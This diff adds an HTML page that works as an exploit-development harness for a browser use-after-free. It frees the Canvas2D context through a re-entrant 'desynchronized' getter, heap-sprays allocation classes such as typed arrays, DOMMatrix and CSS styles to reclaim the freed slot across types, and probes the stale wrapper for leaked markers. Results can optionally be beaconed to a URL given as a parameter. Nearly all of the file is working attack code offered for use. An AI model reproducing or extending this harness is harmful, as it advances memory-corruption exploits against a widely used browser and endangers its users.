@@ -1,0 +1,283 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate">
+<title>P570 Cross-class reclaim</title>
+<style>
+  html, body { margin: 0; padding: 20px; background: #0d0d0d; color: #e8e8e8;
+               font: 18px/1.4 monospace; }
+  h1 { color: #fff; font-size: 24px; margin: 0 0 6px; }
+  #status { color: #7CFFB2; font-size: 19px; margin-bottom: 10px; }
+  pre { white-space: pre-wrap; word-break: break-all; color: #ffd866;
+        background: #171717; border: 1px solid #333; padding: 14px;
+        min-height: 260px; }
+  .hint { color: #8a8a8a; font-size: 15px; margin-top: 10px; }
+</style>
+</head>
+<body>
+<h1>P570 cross-class reclaim of the Canvas2D UAF</h1>
+<div id="status">starting...</div>
+<pre id="log"></pre>
+<div class="hint">
+Goal: free the Canvas2D context via the desynchronized getter, reclaim its slot
+with a different allocation class, then drive the stale wrapper. A class whose
+marker comes back through getTransform(), or which crashes the tab on the stale
+call, is a cross-type reclaim candidate. Progress survives crashes in
+localStorage; just reopen the page to resume.
+</div>
+<script>
+function getParam(n) {
+  var m = location.search.match(new RegExp('[?&]' + n + '=([^&]*)'));
+  return m ? decodeURIComponent(m[1]) : '';
+}
+var LOGKEY = 'p570_log_v1';
+var DONEKEY = 'p570_done_v1';
+var BEACON = getParam('beacon');
+var SPRAY = parseInt(getParam('n') || '64', 10);
+var ONLY = getParam('cls');
+var logEl = document.getElementById('log');
+var statusEl = document.getElementById('status');
+var retained = [];
+
+(function restore() {
+  try {
+    var p = localStorage.getItem(LOGKEY);
+    if (p) logEl.textContent = 'previous session:\n' + p;
+  } catch (e) {}
+})();
+
+function emit(tag, msg) {
+  var line = tag + ' ' + (msg === undefined ? '' : msg);
+  logEl.textContent += line + '\n';
+  try { localStorage.setItem(LOGKEY, logEl.textContent); } catch (e) {}
+  if (statusEl) statusEl.textContent = line.slice(0, 150);
+  if (BEACON) {
+    try {
+      var u = BEACON + (BEACON.indexOf('?') >= 0 ? '&' : '?') +
+        'm=' + encodeURIComponent(line.slice(0, 300)) + '&t=' + Date.now();
+      var x = new XMLHttpRequest(); x.open('GET', u, true); x.send(null);
+    } catch (e) {}
+  }
+}
+window.onerror = function (m) { emit('ERR', String(m).slice(0, 160)); };
+
+var SA = 11.110011, SB = 22.220022, SC = 33.330033;
+var SD = 44.440044, SE = 55.550055, SF = 66.660066;
+var MK = 13.130013;   // marker double used by byte-view classes
+
+function close(x, y) { return Math.abs(x - y) < 0.0001; }
+
+/* ---------- UAF trigger (same as p553, confirmed on 14.23) ---------- */
+function trigger() {
+  var canvas = document.createElement('canvas');
+  canvas.width = 1; canvas.height = 1;
+  document.body.appendChild(canvas);
+  retained.push(canvas);
+  var inner = null, fired = 0, opts = {};
+  Object.defineProperty(opts, 'desynchronized', {
+    get: function () {
+      fired++;
+      if (fired === 1) inner = canvas.getContext('2d');
+      return false;
+    },
+    enumerable: true
+  });
+  var outer = null;
+  try { outer = canvas.getContext('2d', opts); } catch (e) { emit('ERR', 'getContext ' + e); }
+  retained.push(outer, inner);
+  return { canvas: canvas, inner: inner, outer: outer, fired: fired };
+}
+
+/* ---------- class registry: alloc() returns sprayed objects ---------- */
+var classes = {
+  none: { alloc: function () {
+    var a = [];
+    for (var i = 0; i < SPRAY; i++) a.push(('pad' + (i % 10)).repeat(8));
+    return a;
+  }},
+  ctx: { alloc: function () {
+    var a = [];
+    for (var i = 0; i < SPRAY; i++) {
+      var c = document.createElement('canvas'); c.width = 1; c.height = 1;
+      var x = c.getContext('2d');
+      if (x) { x.setTransform(SA, SB, SC, SD, SE, SF); a.push(x); retained.push(c, x); }
+    }
+    return a;
+  }},
+  typed300: { alloc: function () { return typedSpray(0x300); } },
+  typed100: { alloc: function () { return typedSpray(0x100); } },
+  typed800: { alloc: function () { return typedSpray(0x800); } },
+  imagedata: { alloc: function () {
+    var a = [];
+    for (var i = 0; i < SPRAY; i++) {
+      try {
+        var d = new ImageData(1, 1);
+        d.data[0] = 0x41; d.data[1] = 0x42; d.data[2] = 0x43; d.data[3] = 0xff;
+        a.push(d); retained.push(d);
+      } catch (e) {}
+    }
+    return a;
+  }},
+  dommatrix: { alloc: function () {
+    var a = [];
+    for (var i = 0; i < SPRAY; i++) {
+      try {
+        var m = new DOMMatrix();
+        m.m11 = MK; m.m12 = MK; m.m13 = MK; m.m14 = MK;
+        m.m21 = MK; m.m22 = MK; m.m23 = MK; m.m24 = MK;
+        m.m41 = MK; m.m42 = MK;
+        a.push(m); retained.push(m);
+      } catch (e) {}
+    }
+    return a;
+  }},
+  cssstyle: { alloc: function () {
+    var a = [];
+    for (var i = 0; i < SPRAY; i++) {
+      try {
+        var s = document.createElement('div').style;
+        s.width = MK + 'px'; s.height = MK + 'px'; s.opacity = '0.5';
+        s.zIndex = '1313'; s.marginLeft = MK + 'px';
+        a.push(s); retained.push(s);
+      } catch (e) {}
+    }
+    return a;
+  }},
+  fontface: { alloc: function () {
+    var a = [];
+    for (var i = 0; i < SPRAY; i++) {
+      try {
+        var f = new FontFace('pf' + i, 'local(Arial)');
+        a.push(f); retained.push(f);
+      } catch (e) {}
+    }
+    return a;
+  }},
+  path2d: { alloc: function () {
+    var a = [];
+    for (var i = 0; i < SPRAY; i++) {
+      try {
+        var p = new Path2D();
+        p.rect(0, 0, MK, MK);
+        a.push(p); retained.push(p);
+      } catch (e) {}
+    }
+    return a;
+  }},
+  gradient: { alloc: function () {
+    var a = [];
+    var c = document.createElement('canvas'); c.width = 1; c.height = 1;
+    var g = c.getContext('2d');
+    for (var i = 0; i < SPRAY; i++) {
+      try {
+        var gr = g.createLinearGradient(0, 0, MK, MK);
+        gr.addColorStop(0, '#414243'); gr.addColorStop(1, '#a1a2a3');
+        a.push(gr); retained.push(gr);
+      } catch (e) {}
+    }
+    retained.push(c, g);
+    return a;
+  }},
+  pattern: { alloc: function () {
+    var a = [];
+    var c = document.createElement('canvas'); c.width = 1; c.height = 1;
+    var g = c.getContext('2d');
+    for (var i = 0; i < SPRAY; i++) {
+      try { a.push(g.createPattern(c, 'repeat')); retained.push(a[a.length - 1]); }
+      catch (e) {}
+    }
+    retained.push(c, g);
+    return a;
+  }}
+};
+
+function typedSpray(size) {
+  var a = [];
+  for (var i = 0; i < SPRAY; i++) {
+    try {
+      var u = new Uint8Array(size);
+      var f = new Float64Array(u.buffer);
+      for (var k = 0; k < f.length; k++) f[k] = MK;
+      a.push(u); retained.push(u);
+    } catch (e) {}
+  }
+  return a;
+}
+
+function doneList() {
+  try { return JSON.parse(localStorage.getItem(DONEKEY) || '[]'); } catch (e) { return []; }
+}
+function markDone(name) {
+  var d = doneList(); if (d.indexOf(name) < 0) d.push(name);
+  try { localStorage.setItem(DONEKEY, JSON.stringify(d)); } catch (e) {}
+}
+
+function probeClass(name, fn) {
+  emit('CLASS', name + ' spray=' + SPRAY);
+  var r = trigger();
+  if (!r.inner || r.inner === r.outer) { emit('NOPATCH', name); return false; }
+  var objs = [];
+  try { objs = fn(); } catch (e) { emit('ALLOC-ERR', name + ' ' + e); }
+  emit('SPRAYED', name + ' n=' + (objs ? objs.length : 0));
+  /* the risky part: drive the stale wrapper; localstorage already has the class name */
+  var m = null;
+  try { m = r.inner.getTransform(); } catch (e) { emit('READ-ERR', name + ' ' + e); }
+  if (m) {
+    emit('MATRIX', name + ' a=' + m.a + ' b=' + m.b + ' c=' + m.c +
+         ' d=' + m.d + ' e=' + m.e + ' f=' + m.f);
+    if (close(m.a, SA) && close(m.b, SB)) emit('CTX-ALIAS', name + ' control reclaim');
+    if (close(m.a, MK) || close(m.e, MK) || close(m.f, MK)) emit('MARKER-HIT', name);
+  }
+  try {
+    emit('PROPS', name + ' lineWidth=' + r.inner.lineWidth +
+         ' font=' + String(r.inner.font).slice(0, 40) +
+         ' globalAlpha=' + r.inner.globalAlpha);
+  } catch (e) { emit('PROP-ERR', name + ' ' + e); }
+  /* per-class observable checks for marker corruption */
+  try {
+    if (name.indexOf('typed') === 0 && objs && objs.length) {
+      var hits = 0, off = -1;
+      for (var i = 0; i < objs.length && hits < 3; i++) {
+        var f = new Float64Array(objs[i].buffer);
+        for (var k = 0; k < f.length; k++) {
+          if (close(f[k], SA) || close(f[k], SB)) { hits++; off = k; break; }
+        }
+      }
+      emit('TYPED-SCAN', 'canvas-written marker hits=' + hits + ' off=' + off);
+    }
+    if (name === 'dommatrix' && objs && objs.length) {
+      emit('MATRIX-CHK', 'm11=' + objs[0].m11 + ' m41=' + objs[0].m41);
+    }
+    if (name === 'imagedata' && objs && objs.length) {
+      emit('IMGDATA-CHK', 'w=' + objs[0].width + ' h=' + objs[0].height +
+           ' d0=' + objs[0].data[0] + ' d1=' + objs[0].data[1]);
+    }
+    if (name === 'cssstyle' && objs && objs.length) {
+      emit('STYLE-CHK', 'width=' + objs[0].width + ' z=' + objs[0].zIndex);
+    }
+  } catch (e) { emit('CHK-ERR', name + ' ' + e); }
+  emit('ALIVE', name);
+  return true;
+}
+
+(function run() {
+  emit('START', 'ua=' + navigator.userAgent.slice(0, 80) + ' spray=' + SPRAY);
+  var names = ONLY ? [ONLY] : Object.keys(classes);
+  var done = doneList();
+  emit('RESUME', 'done=[' + done.join(',') + ']');
+  for (var i = 0; i < names.length; i++) {
+    var name = names[i];
+    if (!classes[name]) { emit('NO-CLASS', name); continue; }
+    if (done.indexOf(name) >= 0) { emit('SKIP', name); continue; }
+    var ok = probeClass(name, classes[name].alloc);
+    if (!ok) continue;
+    markDone(name);
+    emit('DONE-CLASS', name);
+  }
+  emit('ALL-DONE', 'classes tested; reopen with ?cls=<name> to retry one');
+})();
+</script>
+</body>
+</html>
